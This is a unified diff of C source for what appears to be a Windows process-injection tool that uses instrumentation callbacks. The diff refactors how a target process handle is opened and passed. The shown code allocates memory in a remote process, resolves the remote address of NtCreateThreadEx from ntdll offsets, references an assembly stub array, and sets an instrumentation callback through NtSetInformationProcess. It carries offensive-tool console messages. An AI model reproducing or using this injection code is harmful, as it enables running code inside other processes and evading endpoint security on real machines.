@@ -45,22 +45,10 @@ unsigned char asm_NtcreateThreadEx[] = {
 
 
 
-BOOL InstrumentationCallback(LPCWSTR lpProcessName) {
+BOOL InstrumentationCallback(HANDLE hProcess) {
 
 	NTSTATUS Status = NULL;
-	HANDLE hProcess = NULL;
-	DWORD pid = 0;
 
-	printf("[*] Opening Process %ls handle \n", lpProcessName);
-	if (!EnumProcess(lpProcessName, &hProcess)) {
-		printf("[!] EnumProcess Failed with %lu \n", GetLastError());
-		return FALSE;
-	}
-
-	pid = GetProcessId(hProcess);
-	printf("[+] PID FOUND !! [ %d ]\n", pid);
-	printf("[#] Press <Enter> to allocate remote address ...");
-	(void)getchar();
 
 	// ALLOCATIONS
 	LPVOID remoteFlag = VirtualAllocEx(hProcess, NULL, 1, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
@@ -85,7 +73,7 @@ BOOL InstrumentationCallback(LPCWSTR lpProcessName) {
 	DWORD_PTR offset = (DWORD_PTR)localNtCreateThreadEx - (DWORD_PTR)(hNtdll);
 
 
-	uint64_t ntdllBase = GetNtdllbase(L"ntdll.dll");
+	uint64_t ntdllBase = GetNtdllbase(L"ntdll.dll", GetProcessId(hProcess));
 	// calculate where the function lives inside notepad mem
 	// exmaple NTDLL NtCreateThreadEx will be loaded excalt 0xABC00 offset
 	uint64_t remoteCreatethreadEx = ntdllBase + offset;
@@ -197,14 +185,24 @@ int wmain(int argc, wchar_t* argv[]) {
 		return 0;
 	}
 
+	HANDLE hProcess = NULL;
+
 	if (!Privileges()) {
 		printf("[!] You are Not admin \n");
 		return 1;
 	}
 
+	printf("[*] Opening Process %ls handle \n", argv[1]);
+	if (!GetProcessIdHandle(argv[1], &hProcess)) {
+		printf("[!] GetProcessIdHandle Failed with %lu \n", GetLastError());
+		return FALSE;
+	}
 
+	printf("[+] Process ID is [ %d ] \n", GetProcessId(hProcess));
+	printf("[#] Press <Enter> to allocate remote address ...");
+	(void)getchar();
 	
-	if (!InstrumentationCallback(argv[1])) {
+	if (!InstrumentationCallback(hProcess)) {
 		printf("[!] InstrumentationCallback failed with error %d \n", GetLastError());
 		return FALSE;
 	}
@@ -222,5 +220,6 @@ int wmain(int argc, wchar_t* argv[]) {
 	hInfo.Callback = NULL;
 	NtSetInformationProcess(GetCurrentProcess(), 0x28, &hInfo, sizeof(hInfo));
 
+	CloseHandle(hProcess);
 	return 0;
 }
